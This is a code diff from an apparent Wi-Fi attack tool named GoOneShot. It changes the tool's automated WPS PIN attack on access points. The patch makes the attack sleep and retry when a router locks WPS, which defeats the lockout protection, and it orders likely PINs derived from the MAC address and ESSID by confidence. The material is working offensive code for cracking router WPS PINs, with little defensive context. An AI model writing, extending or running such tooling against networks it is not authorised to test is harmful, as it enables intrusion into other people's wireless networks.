@@ -1,6 +1,8 @@
 package attack
 
 import (
+	"time"
+
 	"GoOneShot/internal/ui"
 	"GoOneShot/internal/wps"
 )
@@ -29,6 +31,7 @@ func (c *Companion) AutoPwn(bssid string, showPixie, pixieForce bool) bool {
 		return false
 	}
 
+	c.printCandidateTable(candidates)
 	ui.Stepf("Auto mode: phase 2 — trying %d candidate PIN(s)", len(candidates))
 	for i, cand := range candidates {
 		if Interrupted() {
@@ -77,8 +80,18 @@ func (c *Companion) tryLikelyPins(bssid string) bool {
 func (c *Companion) autoShouldStop() bool {
 	switch c.status.Status {
 	case "WPS_LOCKED":
-		ui.Warnf("AP has WPS locked — stopping auto attack")
-		return true
+		c.lockouts++
+		if c.lockouts > 3 {
+			ui.Failf("AP remains locked after 3 waits — aborting")
+			return true
+		}
+		ui.Warnf("AP has WPS locked (wait %d/3) — sleeping 60s…", c.lockouts)
+		if !c.sleepInterruptible(60 * time.Second) {
+			return true
+		}
+		c.status.Status = ""
+		ui.Infof("Lockout expired — retrying")
+		return false
 	case "WPS_TIMEOUT":
 		ui.Warnf("No WPS registration (weak link or external registrar disabled) — stopping auto attack")
 		return true
@@ -86,22 +99,39 @@ func (c *Companion) autoShouldStop() bool {
 	return Interrupted()
 }
 
-// autoPinCandidates returns a de-duplicated, priority-ordered list of PINs to
-// try: vendor OUI-matched first, then any other MAC-derived PINs. Empty PINs are
-// skipped (they cannot be sent as a registrar PIN).
+// autoPinCandidates returns a de-duplicated, confidence-ordered list of PINs to
+// try. Uses GetSuggestedFull which includes FTE (ESSID-derived) candidates and
+// confidence levels when an ESSID is known.
 func (c *Companion) autoPinCandidates(bssid string) []wps.SuggestedPin {
+	pins := c.gen.GetSuggestedFull(bssid, c.essid)
 	seen := make(map[string]bool)
 	var out []wps.SuggestedPin
-	add := func(pins []wps.SuggestedPin) {
-		for _, p := range pins {
-			if p.Pin == "" || seen[p.Pin] {
-				continue
-			}
-			seen[p.Pin] = true
-			out = append(out, p)
+	for _, p := range pins {
+		if p.Pin == "" || seen[p.Pin] {
+			continue
 		}
+		seen[p.Pin] = true
+		out = append(out, p)
 	}
-	add(c.gen.GetSuggested(bssid))  // vendor-matched (most likely)
-	add(c.gen.GetAll(bssid, false)) // other MAC-derived algorithms
 	return out
+}
+
+// printCandidateTable prints a formatted table of PIN candidates with
+// confidence levels and reasons.
+func (c *Companion) printCandidateTable(pins []wps.SuggestedPin) {
+	ui.Rule()
+	ui.Infof("PIN Candidates (%d total, sorted by confidence):", len(pins))
+	ui.Rule()
+	for i, p := range pins {
+		conf := p.Confidence
+		if conf == "" {
+			conf = "MED"
+		}
+		reason := p.Reason
+		if reason == "" {
+			reason = "MAC match"
+		}
+		ui.Infof("  %2d. [%s] %s  %s  (%s)", i+1, conf, p.Pin, p.Name, reason)
+	}
+	ui.Rule()
 }
